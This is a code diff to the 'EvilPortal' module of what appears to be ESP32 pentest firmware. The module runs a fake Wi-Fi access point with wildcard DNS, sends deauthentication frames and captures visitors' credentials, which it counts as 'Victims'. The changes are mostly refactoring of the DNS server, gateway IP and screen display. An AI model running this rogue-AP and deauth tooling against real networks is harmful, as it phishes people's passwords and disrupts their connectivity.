@@ -9,11 +9,17 @@
 #include "esp_wifi.h"
 #include "wifi_atks.h"
 
+static DNSServer &sharedEvilPortalDnsServer() {
+    static DNSServer server;
+    return server;
+}
+
 EvilPortal::EvilPortal(
     String tssid, uint8_t channel, bool deauth, bool verifyPwd, bool autoMode, bool backgroundMode
 )
     : apName(tssid), _channel(channel), _deauth(deauth), _verifyPwd(verifyPwd), _autoMode(autoMode),
       _backgroundMode(backgroundMode), webServer(80), _launchTime(millis()) {
+    dnsServer = &sharedEvilPortalDnsServer();
 
     _originalWifiMode = WiFi.getMode();
     _wifiWasConnected = (WiFi.status() == WL_CONNECTED);
@@ -53,7 +59,9 @@ void EvilPortal::CaptiveRequestHandler::handleRequest(AsyncWebServerRequest *req
 }
 
 bool EvilPortal::setup() {
-    if (apGateway == IPAddress((uint32_t)0)) apGateway = IPAddress(192, 168, 4, 1);
+    if (apGateway == IPAddress((uint32_t)0)) {
+        if (!apGateway.fromString(bruceConfig.evilPortalGatewayIp)) apGateway = IPAddress(172, 0, 0, 1);
+    }
     if (apName.isEmpty()) apName = "Free Wifi";
 
     if (_autoMode) {
@@ -98,6 +106,10 @@ bool EvilPortal::setup() {
     }
 
     options = {
+        {"Default",
+         [this]() {
+             if (!apGateway.fromString(bruceConfig.evilPortalGatewayIp)) apGateway = IPAddress(172, 0, 0, 1);
+         }                                                                 },
         {"172.0.0.1",   [this]() { apGateway = IPAddress(172, 0, 0, 1); }  },
         {"192.168.4.1", [this]() { apGateway = IPAddress(192, 168, 4, 1); }},
     };
@@ -128,7 +140,7 @@ void EvilPortal::beginAP() {
     while (millis() - tmp < 3000) yield();
 
     setupRoutes();
-    dnsServer.start(53, "*", WiFi.softAPIP());
+    dnsServer->start(53, "*", WiFi.softAPIP());
     webServer.begin();
 }
 
@@ -244,7 +256,7 @@ void EvilPortal::setupRoutes() {
 
 void EvilPortal::restartWiFi(bool reset) {
     webServer.end();
-    dnsServer.stop();
+    dnsServer->stop();
     vTaskDelay(100 / portTICK_PERIOD_MS);
 
     _captiveHandler = nullptr;
@@ -254,7 +266,7 @@ void EvilPortal::restartWiFi(bool reset) {
     vTaskDelay(100 / portTICK_PERIOD_MS);
 
     setupRoutes();
-    dnsServer.start(53, "*", WiFi.softAPIP());
+    dnsServer->start(53, "*", WiFi.softAPIP());
     webServer.begin();
 
     if (reset) resetCapturedCredentials();
@@ -275,7 +287,7 @@ void EvilPortal::loop() {
             shouldRedraw = false;
         }
 
-        dnsServer.processNextRequest();
+        dnsServer->processNextRequest();
 
         if (!isDeauthHeld && (millis() - lastDeauthTime) > 250 && _deauth) {
             send_raw_frame(deauth_frame, 26);
@@ -319,7 +331,7 @@ void EvilPortal::loop() {
                 webServer.end();
                 vTaskDelay(200 / portTICK_PERIOD_MS);
 
-                dnsServer.stop();
+                dnsServer->stop();
                 vTaskDelay(100 / portTICK_PERIOD_MS);
 
                 WiFi.mode(_originalWifiMode);
@@ -342,7 +354,7 @@ void EvilPortal::loop() {
 
 void EvilPortal::processRequests() {
     if (!_backgroundMode) return;
-    dnsServer.processNextRequest();
+    dnsServer->processNextRequest();
     if (totalCapturedCredentials != (previousTotalCapturedCredentials + 1)) {
         previousTotalCapturedCredentials = totalCapturedCredentials - 1;
     }
@@ -391,40 +403,32 @@ void EvilPortal::checkAndExtendDuration() {
 }
 
 void EvilPortal::drawScreen() {
-    // drawMainBorderWithTitle("EVIL PORTAL");  // VHNF-original
-    // String subtitle = "AP: " + apName.substring(0, 30);  // VHNF-original
-    // if (apName.length() > 30) subtitle += "..."; // VHNF-original
-    // printSubtitle(subtitle); // VHNF-original
+    drawMainBorderWithTitle("EVIL PORTAL");
 
-    drawMainBorder(true);                                        // VHNF-alt
-    tft.setCursor(5, BORDER_PAD_Y);                              // VHNF-alt
-    tft.setTextColor(bruceConfig.priColor, bruceConfig.bgColor); // VHNF-alt
-    tft.setTextSize(FP);                                         // VHNF-alt
-    String title_ep_ap = "EVIL PT: " + apName.substring(0, 30);  // VHNF-alt
-    padprintln(title_ep_ap);                                     // VHNF-alt
-
-    padprintln("");
+    String subtitle = "AP: " + apName.substring(0, 30);
+    if (apName.length() > 30) subtitle += "...";
+    printSubtitle(subtitle);
 
     String apIp = WiFi.softAPIP().toString();
+    padprintln("");
     if (bruceConfig.evilPortalEndpoints.showEndpoints) {
         if (bruceConfig.evilPortalEndpoints.allowGetCreds) {
-            padprintln("creds: " + apIp + bruceConfig.evilPortalEndpoints.getCredsEndpoint);
+            padprintln("-> " + apIp + bruceConfig.evilPortalEndpoints.getCredsEndpoint + " -> get creds");
         } else {
             padprintln("-> cred access disabled");
         }
         if (bruceConfig.evilPortalEndpoints.allowSetSsid) {
-            padprintln("ssid: " + apIp + bruceConfig.evilPortalEndpoints.setSsidEndpoint);
+            padprintln("-> " + apIp + bruceConfig.evilPortalEndpoints.setSsidEndpoint + " -> set ssid");
         } else {
             padprintln("-> SSID change disabled");
         }
     } else {
         padprintln("Endpoints hidden");
     }
-
     padprintln("");
 
-    // padprintln("Captive Portal: ACTIVE");  // VHNF-original
-    // padprintln("Notifications: ENABLED");  // VHNF-original
+    padprintln("Captive Portal: ACTIVE");
+    padprintln("Notifications: ENABLED");
 
     if (!_verifyPwd) {
         padprint("Victims: " + String(totalCapturedCredentials));
@@ -793,7 +797,10 @@ void EvilPortal::saveToCSV(const String &csvLine, bool isAPname) {
     log_i("data saved");
 }
 
-void EvilPortal::apName_from_keyboard() { apName = keyboard("Free Wifi", 30, "Evil Portal SSID:"); }
+void EvilPortal::apName_from_keyboard() {
+    apName = keyboard("Free Wifi", 30, "Evil Portal SSID:");
+    if (apName == "\x1B") apName = "Free Wifi";
+}
 
 bool EvilPortal::verifyCreds(String &Ssid, String &Password) {
     bool isConnected = false;
